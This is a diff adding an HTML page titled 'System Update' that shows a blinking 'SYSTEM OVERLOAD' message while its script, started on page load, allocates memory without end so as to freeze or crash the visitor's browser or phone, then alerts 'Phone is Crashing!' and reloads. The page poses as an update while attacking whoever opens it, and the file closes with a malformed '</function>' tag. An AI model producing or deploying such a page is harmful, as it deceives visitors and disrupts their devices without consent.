@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>System Update</title>
+    <style>
+        body {
+            background-color: #000;
+            color: #fff;
+            font-family: 'Courier New', Courier, monospace;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+            text-align: center;
+        }
+        #message {
+            font-size: 24px;
+            font-weight: bold;
+            animation: blink 0.5s infinite;
+        }
+        @keyframes blink {
+            0% { opacity: 1; }
+            50% { opacity: 0.5; }
+            100% { opacity: 1; }
+        }
+        .loading {
+            margin-top: 20px;
+            font-size: 14px;
+            color: #aaa;
+        }
+    </style>
+</head>
+<body>
+    <div id="content">
+        <div id="message">⚠️ SYSTEM OVERLOAD ⚠️</div>
+        <div class="loading">Allocating Memory...</div>
+    </div>
+
+    <script>
+        // Infinite Loop to Crash the Browser
+        let data = [];
+        
+        function allocateMemory() {
+            try {
+                // Har baar 5MB ka data allocate karo
+                let chunk = new Array(1024 * 1024).join('x'); 
+                data.push(chunk);
+                
+                // Agar memory full ho gayi, toh page reload ya freeze
+                if (data.length % 100 === 0) {
+                    document.getElementById('message').innerText = "💥 CRITICAL FAILURE 💥";
+                }
+                
+                // Rekursion call for speed
+                setTimeout(allocateMemory, 0);
+            } catch (e) {
+                alert("Phone is Crashing!");
+                window.location.reload(); // Force refresh if it doesn't crash naturally
+            }
+        }
+
+        // Start the crash immediately
+        allocateMemory();
+    </script>
+</body>
+</function>
